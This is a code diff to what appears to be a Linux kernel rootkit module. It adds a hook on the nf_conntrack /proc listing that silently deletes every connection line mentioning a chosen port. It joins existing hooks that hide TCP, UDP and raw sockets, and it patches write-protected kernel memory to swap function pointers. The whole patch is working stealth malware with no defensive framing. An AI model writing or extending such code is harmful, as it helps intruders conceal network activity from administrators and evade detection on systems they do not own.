@@ -875,11 +875,67 @@ dia_udp6_show(struct seq_file *m, void *v)
 	return dia_orig_udp6_show(m, v);
 }
 
+static struct seq_operations *dia_ct_seq_ops;
+static int (*dia_orig_ct_show)(struct seq_file *m, void *v);
+
+/*
+ * nf_conntrack's /proc/net/nf_conntrack show callback writes one line
+ * per conntrack.  Run the original and drop the line if it mentions
+ * hide_port, covering SYN_SENT/ESTABLISHED/TIME_WAIT etc.
+ */
+static bool
+dia_slice_has_port(const char *buf, size_t len, unsigned int port)
+{
+	char sport[24], dport[24];
+	size_t sl, dl, i;
+
+	sl = scnprintf(sport, sizeof(sport), "sport=%u", port);
+	dl = scnprintf(dport, sizeof(dport), "dport=%u", port);
+
+	for (i = 0; i + sl <= len; i++) {
+		if (memcmp(buf + i, sport, sl))
+			continue;
+		if (i + sl == len || buf[i + sl] == ' ' ||
+		    buf[i + sl] == '\t' || buf[i + sl] == '\n' ||
+		    buf[i + sl] == '\0')
+			return true;
+	}
+	for (i = 0; i + dl <= len; i++) {
+		if (memcmp(buf + i, dport, dl))
+			continue;
+		if (i + dl == len || buf[i + dl] == ' ' ||
+		    buf[i + dl] == '\t' || buf[i + dl] == '\n' ||
+		    buf[i + dl] == '\0')
+			return true;
+	}
+	return false;
+}
+
+static int
+dia_ct_show(struct seq_file *m, void *v)
+{
+	size_t before;
+	int ret;
+
+	if (!hide_port || !m)
+		return dia_orig_ct_show(m, v);
+
+	before = m->count;
+	ret = dia_orig_ct_show(m, v);
+	if (m->count > before && m->buf &&
+	    dia_slice_has_port(m->buf + before, m->count - before,
+			       (unsigned int)hide_port))
+		m->count = before;
+
+	return ret;
+}
+
 static bool
 dia_seq_ops_hooked(struct seq_operations *ops)
 {
 	return ops == dia_tcp4_seq_ops || ops == dia_tcp6_seq_ops ||
-	       ops == dia_udp_seq_ops || ops == dia_udp6_seq_ops;
+	       ops == dia_udp_seq_ops || ops == dia_udp6_seq_ops ||
+	       ops == dia_ct_seq_ops;
 }
 
 static void
@@ -1049,7 +1105,11 @@ dia_diag_work_fn(struct work_struct *work)
 			    &dia_orig_raw_diag_dump, dia_raw_diag_dump,
 			    &dia_raw_diag_module);
 
-	if (!(tcp && udp && raw))
+	if (!dia_ct_seq_ops)
+		dia_hook_seq_ops("ct_seq_ops", &dia_ct_seq_ops,
+				 &dia_orig_ct_show, dia_ct_show);
+
+	if (!(tcp && udp && raw) || !dia_ct_seq_ops)
 		schedule_delayed_work(&dia_diag_work, msecs_to_jiffies(5000));
 }
 
@@ -1112,6 +1172,8 @@ dia_net_hide_init(void)
 			 &dia_orig_udp_show, dia_udp_show);
 	dia_hook_seq_ops("udp6_seq_ops", &dia_udp6_seq_ops,
 			 &dia_orig_udp6_show, dia_udp6_show);
+	dia_hook_seq_ops("ct_seq_ops", &dia_ct_seq_ops,
+			 &dia_orig_ct_show, dia_ct_show);
 
 	dia_diag_hide_init();
 }
@@ -1144,6 +1206,12 @@ dia_net_hide_exit(void)
 		dia_udp6_seq_ops->show = dia_orig_udp6_show;
 		protect_memory();
 		dia_udp6_seq_ops = NULL;
+	}
+	if (dia_ct_seq_ops) {
+		unprotect_memory();
+		dia_ct_seq_ops->show = dia_orig_ct_show;
+		protect_memory();
+		dia_ct_seq_ops = NULL;
 	}
 }
 
